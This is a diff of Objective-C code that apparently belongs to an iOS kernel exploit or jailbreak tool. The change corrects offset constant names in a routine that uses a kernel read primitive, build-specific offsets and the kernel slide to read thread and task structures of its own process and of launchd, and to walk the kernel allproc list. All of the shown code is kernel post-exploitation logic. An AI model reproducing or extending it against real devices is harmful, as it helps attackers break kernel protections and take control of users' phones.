@@ -284,7 +284,7 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                 uint64_t rawTro = 0, rawTroTask = 0, rawCpu = 0;
                 KPRead64(threadPortKobj + KP24A446ThreadCpuDataOffset, &rawCpu);
                 KPRead64(threadPortKobj + KP24A446ThreadTroOffset, &rawTro);
-                KPRead32(threadPortKobj + KP24A46ThreadAstOffset, &selfThreadAst);
+                KPRead32(threadPortKobj + KP24A446ThreadAstOffset, &selfThreadAst);
                 selfThreadCpuData = KPStripKernelPtr39(rawCpu);
                 selfThreadTro = KPStripKernelPtr39(rawTro);
                 if (KPIsKernelPtr39(selfThreadTro)) {
@@ -299,16 +299,16 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
         launchdTask = launchdProc ? (launchdProc + KP24A446ProcTaskOffset) : 0;
         if (launchdTask) {
             uint64_t rawHead = 0;
-            KPRead64(launchdTask + KP24A46TaskThreadsOffset, &rawHead);
-            KPRead32(launchdTask + KP24A46TaskExcGuardOffset, &launchdExcGuard);
+            KPRead64(launchdTask + KP24A446TaskThreadsOffset, &rawHead);
+            KPRead32(launchdTask + KP24A446TaskExcGuardOffset, &launchdExcGuard);
             uint64_t head = KPStripKernelPtr39(rawHead);
-            if (KPIsKernelPtr39(head) && head != launchdTask + KP24A46TaskThreadsOffset) {
+            if (KPIsKernelPtr39(head) && head != launchdTask + KP24A446TaskThreadsOffset) {
                 launchdFirstThr = head;
                 uint64_t rawLTro = 0, rawLTask = 0;
-                KPRead64(launchdFirstThr + KP24A46ThreadTroOffset, &rawLTro);
+                KPRead64(launchdFirstThr + KP24A446ThreadTroOffset, &rawLTro);
                 launchdFirstTro = KPStripKernelPtr39(rawLTro);
                 if (KPIsKernelPtr39(launchdFirstTro)) {
-                    KPRead64(launchdFirstTro + KP24A46ThreadTroTaskOffset, &rawLTask);
+                    KPRead64(launchdFirstTro + KP24A446ThreadTroTaskOffset, &rawLTask);
                     launchdTroTask = KPStripKernelPtr39(rawLTask);
                 }
             }
@@ -316,7 +316,7 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
 
         // Bounded allproc walk
         uint64_t curProc = 0;
-        KPRead64(KP24A46AllprocUnslid + slide, &curProc);
+        KPRead64(KP24A446AllprocUnslid + slide, &curProc);
         NSUInteger maxWalk = (krw_info().sourceGuardSize == 0 || bulkActive) ? 128 : 8;
         while (walked < maxWalk) {
             uint64_t p = KPStripKernelPtr39(curProc);
@@ -326,7 +326,7 @@ static BOOL KPS3RunSelfExceptionRoundtrip(NSMutableString *report) {
                 sawSelfInAllproc = YES;
             }
             uint64_t nextRaw = 0;
-            if (!KPRead64(p + KP24A46ProcListNextOffset, &nextRaw) || nextRaw == 0) break;
+            if (!KPRead64(p + KP24A446ProcListNextOffset, &nextRaw) || nextRaw == 0) break;
             curProc = nextRaw;
         }
 
